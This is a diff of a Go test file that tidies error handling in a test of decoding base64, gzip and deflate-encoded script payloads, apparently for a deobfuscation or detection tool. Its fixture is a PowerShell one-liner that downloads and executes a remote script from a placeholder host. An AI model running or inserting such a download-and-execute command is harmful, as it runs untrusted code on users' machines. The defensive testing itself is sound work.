@@ -5,6 +5,7 @@ import (
 	"compress/flate"
 	"compress/gzip"
 	"encoding/base64"
+	"io"
 	"runtime"
 	"slices"
 	"strings"
@@ -155,12 +156,18 @@ func all(src string) string {
 func TestBase64CutOff(t *testing.T) {
 	const script = "IEX (New-Object Net.WebClient).DownloadString('http://example.com/ü😀/a.ps1'); Write-Output 'done, 12345'"
 	var zipped, deflated bytes.Buffer
-	zw := gzip.NewWriter(&zipped)
-	zw.Write([]byte(script))
-	zw.Close()
-	fw, _ := flate.NewWriter(&deflated, flate.BestCompression)
-	fw.Write([]byte(script))
-	fw.Close()
+	fw, err := flate.NewWriter(&deflated, flate.BestCompression)
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, w := range []io.WriteCloser{gzip.NewWriter(&zipped), fw} {
+		if _, err := w.Write([]byte(script)); err != nil {
+			t.Fatal(err)
+		}
+		if err := w.Close(); err != nil {
+			t.Fatal(err)
+		}
+	}
 	wide := utf16Base64(script)
 	for _, tt := range []struct {
 		name, before, payload, technique string
